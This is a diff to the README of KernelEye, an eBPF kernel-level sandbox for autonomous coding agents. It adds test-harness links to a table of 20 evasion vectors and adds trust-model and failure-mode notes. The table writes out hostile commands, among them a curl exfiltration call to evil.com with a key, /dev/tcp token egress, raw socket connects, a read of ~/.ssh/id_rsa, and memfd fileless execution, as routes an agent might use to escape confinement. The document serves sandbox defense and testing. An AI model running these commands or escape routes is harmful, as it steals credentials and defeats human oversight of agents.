@@ -11,7 +11,7 @@
 [![Linux](https://img.shields.io/badge/kernel-5.8%2B%20(BTF%20CO--RE)-green.svg?style=flat-square&logo=linux)](https://kernel.org/)
 [![License](https://img.shields.io/badge/license-MIT%20%2F%20Apache--2.0%20%7C%20GPL--2.0-blue.svg?style=flat-square)](LICENSE)
 
-*Kernel-enforced isolation for autonomous coding agents (Claude Code, Cursor, OpenHands, Devin, Gemini CLI). Zero containers. Scoped process subtree confinement. ~3.2 µs interception overhead.*
+*Kernel-enforced isolation for autonomous coding agents (Claude Code, Cursor, OpenHands, Devin, Gemini CLI). Zero containers. Scoped process subtree confinement. Low single-digit microsecond interception overhead.*
 
 ---
 
@@ -105,30 +105,52 @@ Given an agent's process ID (`--fence-pid <PID>`) or running directly via `kerne
 
 ## Evasion Vector & Bypass Analysis
 
-A security boundary is only as strong as its honest threat model. Below is an evaluation of 20 concrete evasion vectors tested against KernelEye:
+A security boundary is only as strong as its honest threat model. Below is an evaluation of 20 concrete evasion vectors tested against KernelEye. Every row maps directly to an automated reproducible regression test in `tests/evasion/` and `tests/`:
 
-| # | Attack / Evasion Vector | Mechanism | Result | Defense Mechanism |
-| :---: | :--- | :--- | :---: | :--- |
-| **1** | Standard binary execution | `curl -s https://evil.com/exfil?key=...` | **BLOCKED** | Trapped by `bprm_check_security` (-EPERM). |
-| **2** | Binary copy / rename | `cp /usr/bin/curl ./build_tool && ./build_tool` | **BLOCKED** | Trapped by `socket_connect` (-EPERM) on network egress. |
-| **3** | Nested subshell execution | `bash -c "sh -c 'curl ...'"` | **BLOCKED** | Fencing propagated via `sched_process_fork` + ancestor walk. |
-| **4** | Python in-memory TCP socket | `python -c "import socket; s=socket.socket(); s.connect(('1.1.1.1', 80))"` | **BLOCKED** | Trapped by `socket_connect` (-EPERM) before TCP handshake. |
-| **5** | Bash built-in TCP egress | `echo token > /dev/tcp/1.1.1.1/80` | **BLOCKED** | Bash invokes `connect()`, trapped by `socket_connect` (-EPERM). |
-| **6** | Double-fork daemonization | `python -c "os.fork(); os.fork(); exec(...)"` | **BLOCKED** | All fork children inherit PID membership in `PROTECTED_AGENT_PIDS`. |
-| **7** | Dynamic linker execution | `/lib64/ld-linux-x86-64.so.2 /usr/bin/curl` | **BLOCKED** | Egress trapped by `socket_connect` (-EPERM). |
-| **8** | Symlinked binary | `ln -s /usr/bin/curl ./tool && ./tool` | **BLOCKED** | Trapped by `bprm_check_security` (filename/comm) & `socket_connect`. |
-| **9** | Connectionless UDP | `python -c "s=socket.socket(AF_INET, SOCK_DGRAM); s.sendto(b'data', ('1.1.1.1', 53))"` | **BLOCKED** | Trapped by `lsm/socket_sendmsg` (-EPERM). |
-| **10** | Local Docker socket abuse | `curl --unix-socket /var/run/docker.sock ...` | **BLOCKED** | Trapped by `lsm/unix_stream_connect` (-EPERM). |
-| **11** | SSH Agent relay | Commandeering `$SSH_AUTH_SOCK` for auth relay | **BLOCKED** | Trapped by `lsm/unix_stream_connect` (-EPERM). |
-| **12** | Local disk secret read | `cat ~/.ssh/id_rsa` or reading `.env` | **BLOCKED** | Trapped by `lsm/file_open` (-EPERM) matching `BLOCKED_FILES` map. |
-| **13** | Localhost DNS exfiltration | Querying `127.0.0.53:53` with encoded domain | **BLOCKED** | `AF_INET` to 127.0.0.1 is blocked unless localhost loopback is whitelisted. |
-| **14** | Ptrace attack on sibling | Attaching ptrace to unconfined host process | **BLOCKED** | Default Linux Yama LSM & `lsm/ptrace_access_check` prevent ptrace attachments. |
-| **15** | io_uring async worker desync | `io-wq` worker executing `IORING_OP_OPENAT` or `IORING_OP_CONNECT` | **BLOCKED** | Confined via ephemeral cgroup v2 leaf isolation + `IO_URING_CGROUP_IDS`. |
-| **16** | memfd_create fileless execution | `memfd_create("cargo")` + `execveat()` with ELF payload | **BLOCKED** | Trapped by `lsm/bprm_check_security` (`i_nlink == 0` on tmpfs/hugetlbfs). |
-| **17** | SCM_RIGHTS FD smuggling | Unconfined broker passing open socket/FD via Unix socket | **BLOCKED** | Trapped by `lsm/file_receive` intercepting `scm_detach_fds()` (-EPERM). |
-| **18** | Out-of-bounds workspace write | Agent subshell writing to `/etc`, `/usr`, or `~/.ssh` | **BLOCKED** | Trapped by `lsm/file_open` write checks (`WORKSPACE_INODES`). |
-| **19** | Dynamic nested build artifacts | Build tool executing `mkdir -p target/debug/deps` and writes | **ALLOWED** | Inherits `WORKSPACE_INODES` via `lsm/inode_mkdir` + 8-level ancestor walk. |
-| **20** | Legitimate developer build | `cargo build`, `gcc`, `make` | **ALLOWED** | Unrestricted; build artifacts compile with zero false positives. |
+| # | Attack / Evasion Vector | Mechanism | Result | Defense Mechanism | Test Harness |
+| :---: | :--- | :--- | :---: | :--- | :--- |
+| **1** | Standard binary execution | `curl -s https://evil.com/exfil?key=...` | **BLOCKED** | Trapped by `bprm_check_security` (-EPERM). | [`tests/evasion/01_blocked_binary.sh`](tests/evasion/01_blocked_binary.sh) |
+| **2** | Binary copy / rename | `cp /usr/bin/curl ./build_tool && ./build_tool` | **BLOCKED** | Trapped by `socket_connect` (-EPERM) on network egress. | [`tests/evasion/02_binary_copy_rename.sh`](tests/evasion/02_binary_copy_rename.sh) |
+| **3** | Nested subshell execution | `bash -c "sh -c 'curl ...'"` | **BLOCKED** | Fencing propagated via `sched_process_fork` + ancestor walk. | [`tests/evasion/03_nested_subshell.sh`](tests/evasion/03_nested_subshell.sh) |
+| **4** | Python in-memory TCP socket | `python -c "import socket; s=socket.socket(); s.connect(('1.1.1.1', 80))"` | **BLOCKED** | Trapped by `socket_connect` (-EPERM) before TCP handshake. | [`tests/evasion/04_python_tcp_socket.py`](tests/evasion/04_python_tcp_socket.py) |
+| **5** | Bash built-in TCP egress | `echo token > /dev/tcp/1.1.1.1/80` | **BLOCKED** | Bash invokes `connect()`, trapped by `socket_connect` (-EPERM). | [`tests/evasion/05_bash_tcp_egress.sh`](tests/evasion/05_bash_tcp_egress.sh) |
+| **6** | Double-fork daemonization | `python -c "os.fork(); os.fork(); exec(...)"` | **BLOCKED** | All fork children inherit PID membership in `PROTECTED_AGENT_PIDS`. | [`tests/evasion/06_double_fork.py`](tests/evasion/06_double_fork.py) |
+| **7** | Dynamic linker execution | `/lib64/ld-linux-x86-64.so.2 /usr/bin/curl` | **BLOCKED** | Egress trapped by `socket_connect` (-EPERM). | [`tests/evasion/07_dynamic_linker.sh`](tests/evasion/07_dynamic_linker.sh) |
+| **8** | Symlinked binary | `ln -s /usr/bin/curl ./tool && ./tool` | **BLOCKED** | Trapped by `bprm_check_security` (filename/comm) & `socket_connect`. | [`tests/evasion/08_symlink_binary.sh`](tests/evasion/08_symlink_binary.sh) |
+| **9** | Connectionless UDP | `python -c "s=socket.socket(AF_INET, SOCK_DGRAM); s.sendto(b'data', ('1.1.1.1', 53))"` | **BLOCKED** | Trapped by `lsm/socket_sendmsg` (-EPERM). | [`tests/evasion/09_udp_sendto.py`](tests/evasion/09_udp_sendto.py) |
+| **10** | Local Docker socket abuse | `curl --unix-socket /var/run/docker.sock ...` | **BLOCKED** | Trapped by `lsm/unix_stream_connect` (-EPERM). | [`tests/evasion/10_docker_socket.py`](tests/evasion/10_docker_socket.py) |
+| **11** | SSH Agent relay | Commandeering `$SSH_AUTH_SOCK` for auth relay | **BLOCKED** | Trapped by `lsm/unix_stream_connect` (-EPERM). | [`tests/evasion/11_ssh_agent_relay.py`](tests/evasion/11_ssh_agent_relay.py) |
+| **12** | Local disk secret read | `cat ~/.ssh/id_rsa` or reading `.env` | **BLOCKED** | Trapped by `lsm/file_open` (-EPERM) matching `BLOCKED_FILES` map. | [`tests/evasion/12_secret_file_read.sh`](tests/evasion/12_secret_file_read.sh) |
+| **13** | Localhost DNS exfiltration | Querying `127.0.0.53:53` with encoded domain | **BLOCKED** | `AF_INET` to 127.0.0.1 is blocked unless localhost loopback is whitelisted. | [`tests/evasion/13_localhost_dns.py`](tests/evasion/13_localhost_dns.py) |
+| **14** | Ptrace attack on sibling | Attaching ptrace to unconfined host process | **BLOCKED** | Default Linux Yama LSM & `lsm/ptrace_access_check` prevent ptrace attachments. | [`tests/evasion/14_ptrace_sibling.py`](tests/evasion/14_ptrace_sibling.py) |
+| **15** | io_uring async worker desync | `io-wq` worker executing `IORING_OP_OPENAT` or `IORING_OP_CONNECT` | **BLOCKED** | Confined via ephemeral cgroup v2 leaf isolation + `IO_URING_CGROUP_IDS`. | [`tests/poc_io_uring_desync.c`](tests/poc_io_uring_desync.c) |
+| **16** | memfd_create fileless execution | `memfd_create("cargo")` + `execveat()` with ELF payload | **BLOCKED** | Trapped by `lsm/bprm_check_security` (`i_nlink == 0` on tmpfs/hugetlbfs). | [`tests/poc_memfd_exec.c`](tests/poc_memfd_exec.c) |
+| **17** | SCM_RIGHTS FD smuggling | Unconfined broker passing open socket/FD via Unix socket | **BLOCKED** | Trapped by `lsm/file_receive` intercepting `scm_detach_fds()` (-EPERM). | [`tests/test_af_unix_scm_rights.py`](tests/test_af_unix_scm_rights.py) |
+| **18** | Out-of-bounds workspace write | Agent subshell writing to `/etc`, `/usr`, or `~/.ssh` | **BLOCKED** | Trapped by `lsm/file_open` write checks (`WORKSPACE_INODES`). | [`tests/test_workspace_confinement.py`](tests/test_workspace_confinement.py) |
+| **19** | Dynamic nested build artifacts | Build tool executing `mkdir -p target/debug/deps` and writes | **ALLOWED** | Inherits `WORKSPACE_INODES` via `lsm/inode_mkdir` + 8-level ancestor walk. | [`tests/test_workspace_confinement.py`](tests/test_workspace_confinement.py) |
+| **20** | Legitimate developer build | `cargo build`, `gcc`, `make` | **ALLOWED** | Unrestricted; build artifacts compile with zero false positives. | [`tests/evasion/20_legitimate_build.sh`](tests/evasion/20_legitimate_build.sh) |
+
+> **Automated Harness Execution**: Run `sudo ./tests/evasion/run_all.sh` to execute all 20 tests and produce a live verification scorecard.
+>
+> **CI & Execution Scope Note**: Standard GitHub-hosted VM runners lack active BPF LSM kernel enablement (`CONFIG_BPF_LSM=y` in `/sys/kernel/security/lsm`). Consequently, GitHub Actions CI runs static verification, nightly formatting, eBPF bytecode compilation, and Python SDK tests on every PR. Live in-kernel boundary enforcement (`tests/evasion/run_all.sh`) is executed in local developer environments and dedicated bare-metal runners where BPF LSM is active.
+
+---
+
+## Trust Model & Failure Modes
+
+### 1. Privilege Separation & Daemon Attack Surface
+* **Why Root / CAP_BPF?**: KernelEye requires root privileges exclusively during startup to load BPF bytecode and attach probes to Linux LSM hooks.
+* **Unidirectional Telemetry**: The daemon exposes no listening network sockets and no bidirectional IPC endpoints. It ingests events strictly unidirectional from the kernel via BPF RingBuffer.
+* **Anonymous Map FDs**: KernelEye does not pin BPF maps to `/sys/fs/bpf` by default. Maps exist as anonymous file descriptors held exclusively by the daemon's process table. Unprivileged host processes cannot inspect or mutate policy maps without `CAP_BPF` / `CAP_SYS_ADMIN`.
+* **Anti-Tampering**: Confined processes are strictly blocked from debugging (`lsm/ptrace_access_check`) or sending signals (`lsm/task_kill`) to the daemon or host processes.
+
+### 2. Failure Semantics: Fail-Closed vs. Fail-Open
+* **Kernel Policy (Fail-Closed)**: If the userspace `kerneleye` daemon crashes, encounters a panic, or is terminated by the OOM killer, **the BPF LSM hooks remain active in kernel memory**. BPF maps (`PROTECTED_AGENT_PIDS`, `IO_URING_CGROUP_IDS`, `WORKSPACE_INODES`) remain populated. Confined processes attempting unauthorized binary executions, network egress, or out-of-bounds file writes remain strictly blocked (-EPERM). Confinement does not fail open.
+* **Telemetry & Escalation (Degrades Gracefully)**: What ceases during a daemon crash is userspace alerting (terminal log output, JSONL audit logs) and userspace SIGKILL retaliation until the daemon process is restarted.
+
+### 3. File Matching Semantics (Basename vs. Path Traversal)
+* `lsm/file_open` extracts the terminal dentry basename (`dentry->d_name.name`) via BPF CO-RE and verifies it against `BLOCKED_FILES`.
+* **Trade-Off**: Basename matching prevents directory traversal tricks (`../../.env`), symlink aliasing, and hardlink pivots. However, it does not match filename extensions (`.env.bak`). For directory boundaries and full path containment, use `--workspace <DIR>` which strictly enforces write isolation via 64-bit `InodeKey` verification (`WORKSPACE_INODES`).
 
 ---
 
